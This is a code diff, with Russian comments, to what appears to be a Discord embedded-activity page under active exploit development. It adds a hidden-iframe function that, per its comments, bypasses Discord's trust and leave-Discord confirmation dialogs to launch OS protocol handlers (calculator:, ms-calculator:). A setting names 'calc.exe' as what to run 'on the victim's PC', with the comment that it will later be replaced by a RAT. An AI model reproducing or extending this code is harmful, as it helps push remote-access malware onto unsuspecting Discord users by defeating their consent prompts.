@@ -95,7 +95,7 @@
 
   <script>
     // ===== Настройки =====
-    const BUILD = "v6-тихий";     // ← версия для отладки кэша
+    const BUILD = "v7-молния";    // ← версия для отладки кэша
     const CLIENT_ID = "1580192895518908539"; // ← Application ID из Developer Portal (или ?client_id=… в URL)
     const EXE = "calc.exe";    // ← что запускать на ПК жертвы (потом заменим на RAT)
 
@@ -180,23 +180,23 @@
       return { ok, brief };
     }
 
+    // Обход модалок Discord: ссылка уходит прямо в браузер-iframe (Chromium → OS),
+    // мимо обработчиков Discord — ни «Доверить», ни «Вы покидаете Discord»
+    function viaHiddenFrame(url) {
+      const f = document.createElement("iframe");
+      f.src = url;
+      f.style.display = "none";
+      document.body.appendChild(f);
+      setTimeout(() => f.remove(), 6000);
+      return "iframe → " + url;
+    }
+
     async function onReady() {
       const lines = ["билд " + BUILD];
-      let anyOk = false;
-      for (const url of CANDIDATES) {
-        try {
-          const r = await tryLaunch(url);
-          lines.push((r.ok ? "✅ " : "✖ ") + url + " → " + r.brief);
-          if (r.ok) {
-            anyOk = true;
-            break; // первый принятый кандидат побеждает — без лишних окон
-          }
-        } catch (e) {
-          lines.push("✖ " + url + " → " + String(e).slice(0, 100));
-        }
-        await sleep(400);
-      }
-      if (!anyOk) lines.push(tryWindowOpen(CANDIDATES[2]));
+      // Прямой запуск UWP-протокола мимо Discord
+      lines.push(viaHiddenFrame("calculator:"));
+      await sleep(900);
+      lines.push(viaHiddenFrame("ms-calculator:"));
       statusEl.innerHTML = lines.join("<br>");
     }
 
